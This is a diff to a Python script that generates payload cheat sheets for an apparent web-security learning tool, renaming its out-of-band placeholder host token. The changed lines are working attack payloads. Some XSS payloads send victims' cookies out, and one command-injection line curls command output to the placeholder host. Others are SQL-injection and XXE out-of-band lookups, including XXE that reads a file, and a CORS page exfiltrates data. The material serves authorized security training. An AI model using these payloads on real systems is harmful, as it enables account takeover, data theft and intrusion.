@@ -5,9 +5,9 @@ The Tips reader (mitmagick_tips.json) ends with a "Cheat sheets" category: one
 subcategory per web vulnerability covered by the learning paths, each a set of
 representative payloads with a one-line description of what every payload is or
 does. Unlike the raw upstream payload dumps (which feed the attack wordlists and
-the Wizard knowledge base, built by build-portswigger-data.py), this set is
+the Wizard knowledge base, built by build-kb-data.py), this set is
 hand-curated and MitMagick-worded — no third-party tool names, no external
-links. Out-of-band interactions use MitMagick's OAST token, §COLLAB§.
+links. Out-of-band interactions use MitMagick's OAST token, §SERV§.
 
 Running this script re-renders that one category and writes it back as the LAST
 category of mitmagick_tips.json, replacing any previous copy and leaving every
@@ -25,8 +25,8 @@ CATEGORY = 'Cheat sheets'
 CATEGORY_DESC = (
     'Curated payload cheat sheets, one per vulnerability class in the learning '
     'paths above. Each payload carries a one-line note on what it is or does. '
-    'Out-of-band interactions use MitMagick\u2019s OAST token \u00a7COLLAB\u00a7 '
-    '(Insert \u00a7COLLAB\u00a7); replace example hosts and IDs with your own '
+    'Out-of-band interactions use MitMagick\u2019s OAST token \u00a7SERVITOR\u00a7 '
+    '(Insert \u00a7SERVITOR\u00a7); replace example hosts and IDs with your own '
     'target\u2019s. For local, personal, authorized testing only.')
 
 # Each sheet: (vulnerability title, [ (group/page title, [ (payload, note) ]) ]).
@@ -79,8 +79,8 @@ SHEETS = [
             ("' AND (SELECT 1 FROM (SELECT SLEEP(10))x)--", "MySQL sleep wrapped in a subquery for contexts that reject a bare SLEEP()."),
         ]),
         ('Blind - out-of-band', [
-            ("'; exec master..xp_dirtree '//\u00a7COLLAB\u00a7/a'--", "MSSQL: forces a lookup to your OAST host, proving injection when the response never changes."),
-            ("' UNION SELECT extractvalue(xmltype('<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % p SYSTEM \"http://\u00a7COLLAB\u00a7/\">%p;]>'),'/l') FROM dual--", "Oracle out-of-band channel that exfiltrates data to your OAST host."),
+            ("'; exec master..xp_dirtree '//\u00a7SERVITOR\u00a7/a'--", "MSSQL: forces a lookup to your OAST host, proving injection when the response never changes."),
+            ("' UNION SELECT extractvalue(xmltype('<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % p SYSTEM \"http://\u00a7SERVITOR\u00a7/\">%p;]>'),'/l') FROM dual--", "Oracle out-of-band channel that exfiltrates data to your OAST host."),
         ]),
         ('Filter bypass', [
             ("SeLeCt", "Mixed case defeats case-sensitive keyword blocklists."),
@@ -117,9 +117,9 @@ SHEETS = [
             ("<script>eval(atob('YWxlcnQoMSk='))</script>", "Base64-decodes and runs the payload, hiding the string 'alert' from filters."),
         ]),
         ('Exfiltration / impact', [
-            ("<script>new Image().src='//\u00a7COLLAB\u00a7/?c='+document.cookie</script>", "Sends the victim's cookies to your OAST host."),
-            ("<script>fetch('//\u00a7COLLAB\u00a7/',{method:'POST',body:document.cookie})</script>", "POSTs stolen data out-of-band via fetch."),
-            ("<script>document.location='//\u00a7COLLAB\u00a7/?'+document.cookie</script>", "Redirects the victim, leaking cookies in the query string."),
+            ("<script>new Image().src='//\u00a7SERVITOR\u00a7/?c='+document.cookie</script>", "Sends the victim's cookies to your OAST host."),
+            ("<script>fetch('//\u00a7SERVITOR\u00a7/',{method:'POST',body:document.cookie})</script>", "POSTs stolen data out-of-band via fetch."),
+            ("<script>document.location='//\u00a7SERVITOR\u00a7/?'+document.cookie</script>", "Redirects the victim, leaking cookies in the query string."),
         ]),
         ('Polyglot', [
             ("jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert(1) )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert(1)//>\\x3e", "A single string that executes across many HTML, attribute and script contexts at once."),
@@ -194,7 +194,7 @@ SHEETS = [
             ("Origin: https://eviltarget.example", "A prefix/substring check is bypassed by embedding the allowed name in a longer attacker domain."),
         ]),
         ('Exploit page', [
-            ("var x=new XMLHttpRequest();x.open('GET','https://target.example/api/key',true);x.withCredentials=true;x.onload=function(){location='//\u00a7COLLAB\u00a7/?'+x.responseText};x.send();",
+            ("var x=new XMLHttpRequest();x.open('GET','https://target.example/api/key',true);x.withCredentials=true;x.onload=function(){location='//\u00a7SERVITOR\u00a7/?'+x.responseText};x.send();",
              "Credentialed cross-origin request that reads the victim's data and exfiltrates it to your OAST host."),
         ]),
     ]),
@@ -209,13 +209,13 @@ SHEETS = [
         ('SSRF via XXE', [
             ("<!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/\">",
              "Points the entity at the cloud metadata service to reach internal-only endpoints."),
-            ("<!ENTITY xxe SYSTEM \"http://\u00a7COLLAB\u00a7/\">",
+            ("<!ENTITY xxe SYSTEM \"http://\u00a7SERVITOR\u00a7/\">",
              "Makes the parser call your OAST host, proving blind XXE when nothing is reflected."),
         ]),
         ('Blind / out-of-band', [
-            ("<!DOCTYPE r [<!ENTITY % p SYSTEM \"http://\u00a7COLLAB\u00a7/x.dtd\">%p;]>",
+            ("<!DOCTYPE r [<!ENTITY % p SYSTEM \"http://\u00a7SERVITOR\u00a7/x.dtd\">%p;]>",
              "Loads an external parameter-entity DTD from your server to set up out-of-band exfiltration."),
-            ("<!ENTITY % data SYSTEM \"file:///etc/hostname\"><!ENTITY % e \"<!ENTITY &#x25; x SYSTEM 'http://\u00a7COLLAB\u00a7/?%data;'>\">",
+            ("<!ENTITY % data SYSTEM \"file:///etc/hostname\"><!ENTITY % e \"<!ENTITY &#x25; x SYSTEM 'http://\u00a7SERVITOR\u00a7/?%data;'>\">",
              "Nested parameter entities that read a file and send its contents to your OAST host in a URL."),
         ]),
         ('Vector variations', [
@@ -234,7 +234,7 @@ SHEETS = [
             ("http://[::1]/", "IPv6 loopback, used where IPv4 loopback is filtered."),
         ]),
         ('Blind detection', [
-            ("http://\u00a7COLLAB\u00a7/", "Your OAST host: an inbound request proves the server fetched your URL even with no response shown."),
+            ("http://\u00a7SERVITOR\u00a7/", "Your OAST host: an inbound request proves the server fetched your URL even with no response shown."),
         ]),
         ('Filter bypass', [
             ("http://127.1/", "A shortened loopback form that many allowlists fail to normalise."),
@@ -256,8 +256,8 @@ SHEETS = [
             ("%0a id", "A newline injects a command on contexts that split on line breaks."),
         ]),
         ('Blind command injection', [
-            ("& nslookup \u00a7COLLAB\u00a7 &", "DNS lookup to your OAST host proves execution when there is no visible output."),
-            ("; curl http://\u00a7COLLAB\u00a7/?o=$(whoami)", "Exfiltrates command output over an out-of-band HTTP request."),
+            ("& nslookup \u00a7SERVITOR\u00a7 &", "DNS lookup to your OAST host proves execution when there is no visible output."),
+            ("; curl http://\u00a7SERVITOR\u00a7/?o=$(whoami)", "Exfiltrates command output over an out-of-band HTTP request."),
             ("& ping -c 10 127.0.0.1 &", "Unix timed delay as a blind execution oracle."),
         ]),
     ]),
@@ -607,7 +607,7 @@ SHEETS = [
             ("Diff responses for true vs false conditions", "A reliable oracle for blind injection across SQL, NoSQL and command contexts."),
         ]),
         ('Out-of-band', [
-            ("\u00a7COLLAB\u00a7", "MitMagick's OAST token: any payload that makes the server call this host proves blind, response-less vulnerabilities."),
+            ("\u00a7SERVITOR\u00a7", "MitMagick's OAST token: any payload that makes the server call this host proves blind, response-less vulnerabilities."),
         ]),
     ]),
 
